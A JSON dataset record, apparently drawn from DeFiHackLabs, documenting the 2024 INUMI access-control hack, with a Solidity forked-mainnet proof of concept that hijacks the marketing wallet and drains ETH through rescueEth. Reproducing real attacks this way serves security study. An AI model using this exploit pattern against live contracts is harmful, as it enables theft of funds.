@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20240911_inumi",
+  "slug": "inumi_swc103accesscon",
+  "vuln_type": "SWC-103-Access-Control",
+  "protocol_name": "INUMI",
+  "attack_date": "2024-09-11",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "INUMI - Access control - Lost: ~11.7k USD - Lost: ~11.7k USD",
+  "poc_template": "pragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"../interface.sol\";\n\n// @KeyInfo - Total Lost : 11,000 USD\n// Attacker : https://etherscan.io/address/0xd215ffaf0f85fb6f93f11e49bd6175ad58af0dfd\n// Attack Contract : https://etherscan.io/address/0xd129d8c12f0e7aa51157d9e6cc3f7ece2dc84ecd\n// Vulnerable Contract : https://etherscan.io/address/0xdb27d4ff4be1cd04c34a7cb6f47402c37cb73459\n// Attack Tx : https://etherscan.io/tx/0xbeef352f716973043236f73dd5104b9d905fd04b7fc58d9958ac5462e7e3dbc1\n\n// @Info\n// Vulnerable Contract Code : N/A\n\n// @Analysis\n\n// Post-mortem : https://x.com/TenArmorAlert/status/1834504921561100606\n// Twitter Guy : https://x.com/TenArmorAlert/status/1834504921561100606\n// Hacking God : N/A\n\naddress constant addr1 = 0xdb27D4ff4bE1cd04C34A7cB6f47402c37Cb73459;\naddress constant attacker = 0xd215FFaf0F85fB6f93F11E49Bd6175ad58af0Dfd;\naddress constant addr2 = 0xd129D8C12f0e7aA51157D9e6cc3F7Ece2dc84ecD;\n\ninterface ITarget {\n    function setMarketingWallet(address walletAddress) external;\n    function rescueEth() external;\n}\n\ncontract ContractTest is Test {\n    function setUp() public {\n        vm.createSelectFork(\"mainnet\", 20729548);\n        deal(attacker, 1.07297e-13 ether);\n    }\n    \n    function testPoC() public {\n        emit log_named_decimal_uint(\"before attack: balance of attacker\", address(attacker).balance, 18);\n        vm.startPrank(attacker, attacker);\n        AttackerC attC = new AttackerC();\n        deal(address(attC), 5.000000000000028 ether);\n        attC.attack{value: 1.07297e-13 ether}();\n        vm.stopPrank();\n        emit log_named_decimal_uint(\"after attack: balance of attacker\", address(attacker).balance, 18);\n    }\n}\n\n// 0xd129D8C12f0e7aA51157D9e6cc3F7Ece2dc84ecD\ncontract AttackerC {\n    function attack() public payable {\n        ITarget(addr1).setMarketingWallet(address(this));\n        ITarget(addr1).rescueEth();\n        (bool s, ) = attacker.call{value: address(this).balance}(\"\");\n    }\n  \n    fallback() external payable {}\n\n    receive() external payable {}\n}",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2024-09/INUMI_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "~11.7k USD"
+  }
+}
